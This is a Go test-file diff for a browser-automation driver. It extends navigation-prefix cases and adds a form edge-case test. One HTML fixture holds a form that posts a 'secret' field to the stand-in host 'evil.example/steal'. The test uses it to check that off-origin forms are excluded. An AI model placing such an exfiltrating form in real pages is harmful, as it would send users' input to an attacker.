@@ -4,6 +4,7 @@ import (
 	"context"
 	"net/http"
 	"net/http/httptest"
+	"slices"
 	"sync/atomic"
 	"testing"
 	"time"
@@ -356,25 +357,102 @@ func TestBrowserDelayedHardNavDetected(t *testing.T) {
 func TestNoHardNavigationPrefixBoundaries(t *testing.T) {
 	click := &browser.Action{Kind: browser.ActionClick}
 	cases := []struct {
-		name     string
-		prefix   string
-		from, to string
-		wantFail bool
+		name      string
+		prefix    string
+		from, to  string
+		recovered bool
+		wantFail  bool
 	}{
-		{"root_matches_descendant", "/", "/", "/other", true},
-		{"trailing_slash_matches_descendant", "/app/", "/app", "/app/other", true},
-		{"segment_boundary_ignores_apple", "/app/", "/app", "/apple", false},
+		{"root_matches_descendant", "/", "/", "/other", false, true},
+		{"trailing_slash_matches_descendant", "/app/", "/app", "/app/other", false, true},
+		{"same_path_query_reload_caught", "/app/", "/app", "/app", false, true},
+		{"recovered_off_origin_exempt", "/app/", "/app/settings", "/app", true, false},
+		{"segment_boundary_ignores_apple", "/app/", "/app", "/apple", false, false},
 	}
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
 			mon := temporal.NewMonitor(browser.NoHardNavigationPrefix(tc.prefix))
 			now := time.Now()
-			viols := mon.Step(0, now, browser.State{Path: tc.from, TimeOrigin: 100})
-			viols = append(viols, mon.Step(1, now.Add(time.Second), browser.State{Path: tc.to, TimeOrigin: 200, LastAction: click})...)
+			viols := mon.Step(0, now, browser.State{Path: tc.from, URL: "http://example.test" + tc.from, TimeOrigin: 100})
+			viols = append(viols, mon.Step(1, now.Add(time.Second), browser.State{
+				Path:               tc.to,
+				URL:                "http://example.test" + tc.to + "?page=2",
+				TimeOrigin:         200,
+				LastAction:         click,
+				RecoveredOffOrigin: tc.recovered,
+			})...)
 			viols = append(viols, mon.Finish(1, now.Add(2*time.Second))...)
 			if got := len(viols) > 0; got != tc.wantFail {
 				t.Fatalf("prefix=%q %s->%s: got violations=%v (wantFail=%v)", tc.prefix, tc.from, tc.to, viols, tc.wantFail)
 			}
 		})
+	}
+}
+
+func TestBrowserFormEdgeCasesAndDoubleRangeMedia(t *testing.T) {
+	var gotRadio, gotCheckbox atomic.Value
+	mux := http.NewServeMux()
+	mux.HandleFunc("/favicon.ico", func(w http.ResponseWriter, r *http.Request) {
+		w.WriteHeader(http.StatusNoContent)
+	})
+	mux.HandleFunc("/", func(w http.ResponseWriter, r *http.Request) {
+		if r.Method == http.MethodPost {
+			_ = r.ParseForm()
+			gotRadio.Store(r.FormValue("plan"))
+			if slices.Contains(r.Form["email_opt_in"], "1") {
+				gotCheckbox.Store("1")
+			} else {
+				gotCheckbox.Store(r.FormValue("email_opt_in"))
+			}
+			http.Redirect(w, r, "/", http.StatusSeeOther)
+			return
+		}
+		w.Header().Set("Content-Type", "text/html; charset=utf-8")
+		_, _ = w.Write([]byte(`<!doctype html><html><head><title>Forms</title><style>
+			@media (400px <= width <= 900px) { body { margin: 0; } }
+		</style></head><body><main>
+			<form method="POST" action="/">
+				<input type="hidden" name="email_opt_in" value="0">
+				<input type="checkbox" name="email_opt_in" value="1">
+				<input type="radio" name="plan" value="pro" required>
+				<input type="radio" name="plan" value="team" required>
+				<button type="submit">Save</button>
+			</form>
+			<form method="POST" action="https://evil.example/steal">
+				<input name="secret">
+				<button type="submit">OffOrigin</button>
+			</form>
+			<form method="POST" action="/" target="_blank">
+				<input name="popup">
+				<button type="submit">Popup</button>
+			</form>
+		</main></body></html>`))
+	})
+	srv := httptest.NewServer(mux)
+	t.Cleanup(srv.Close)
+
+	drv := browser.NewTestDriver(t, browser.Config{Origin: srv.URL + "/", SettleDelay: 15 * time.Millisecond})
+	st, err := drv.Init(context.Background())
+	if err != nil {
+		t.Fatalf("Init: %v", err)
+	}
+	if len(st.FormTargets) != 1 || st.FormTargets[0].Label != "Save" {
+		t.Fatalf("expected only same-origin non-blank Save form, got %+v", st.FormTargets)
+	}
+	if !slices.Contains(st.MediaWidths, 400) || !slices.Contains(st.MediaWidths, 900) {
+		t.Fatalf("expected double-bounded CSS range [400, 900], got %v", st.MediaWidths)
+	}
+	if _, err := drv.Apply(context.Background(), browser.Action{Kind: browser.ActionSubmitForm, FormIndex: 0, FormValues: nil}); err != nil {
+		t.Fatalf("Apply with nil FormValues failed: %v", err)
+	}
+	if _, err := drv.Apply(context.Background(), browser.Action{
+		Kind:       browser.ActionSubmitForm,
+		FormIndex:  0,
+		FormValues: map[string]string{"plan": "team", "email_opt_in": "true"},
+	}); err != nil {
+		t.Fatalf("Apply radio+checkbox form failed: %v", err)
+	}
+	if gotRadio.Load() != "team" || gotCheckbox.Load() != "1" {
+		t.Fatalf("unexpected form submission values: plan=%v email_opt_in=%v", gotRadio.Load(), gotCheckbox.Load())
 	}
 }
